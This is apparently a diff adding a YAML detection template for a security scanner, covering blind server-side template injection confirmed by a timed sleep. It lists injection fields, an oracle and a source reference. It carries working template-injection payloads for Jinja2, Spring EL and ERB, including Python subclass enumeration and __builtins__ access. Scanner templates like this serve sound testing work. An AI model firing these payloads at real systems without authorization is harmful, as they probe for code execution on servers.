@@ -1,0 +1,45 @@
+id: ssti-blind-timing
+vuln_class: ssti
+title: Blind SSTI confirmed by a server-side sleep in the evaluated expression
+tech_signature:
+  surface:
+  - name
+  - template
+  - message
+  - email
+  - notification
+  - render
+  backend:
+  - jinja2
+  - twig
+  - freemarker
+  - velocity
+  - python
+  - java
+  - ruby
+injection_points:
+- in: json-body
+  field: name|template|subject|body
+- in: query-param
+  field: name|template|msg
+payloads:
+- '{{''''.__class__.__mro__[1].__subclasses__()}}'
+- ${T(java.lang.Thread).sleep(5000)}
+- '{{self.__init__.__globals__.__builtins__.__import__(''time'').sleep(5)}}'
+- <%= sleep(5) %>
+mutations:
+- url-encode
+oracle:
+  type: timing-blind
+  signal: response is delayed by the injected sleep (~5s) when the engine evaluates
+    the expression, with a 0s control returning promptly
+  detect:
+    delay_seconds: 5
+    baseline_fast: true
+severity: critical
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: Server Side Template Injection/README.md
